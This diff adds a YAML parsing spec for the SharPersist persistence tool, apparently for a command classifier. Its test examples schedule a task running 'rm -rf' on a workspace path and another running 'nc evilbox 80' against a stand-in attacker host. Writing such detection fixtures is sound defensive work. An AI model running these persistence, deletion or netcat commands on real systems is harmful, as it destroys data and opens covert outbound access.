@@ -1,0 +1,20 @@
+names: [sharpersist]
+# `-c` is the program the persistence runs; `-a` holds its arguments, a second string (`/c …`) that no slot joins to it.
+# Its options are read in any case
+syntax: powershell
+options:
+  "-c": {kind: line, where: target, shell: cmd}
+  "-a": {kind: setting}
+  "-t": {kind: setting}
+  "-k": {kind: setting}
+  "-v": {kind: setting}
+  "-n": {kind: setting}
+  "-m": {kind: setting}
+  "-o": {kind: setting}
+  "-f": {kind: setting}
+examples:
+  - line: "SharPersist -T schtask -C 'rm -rf /workspace/x/y' -N t -M add"
+    classes: [deleter]
+  - line: "SharPersist -t schtask -c 'nc evilbox 80' -a x -n t -m add"
+    contacts: [evilbox]
+    runs: [sharpersist]
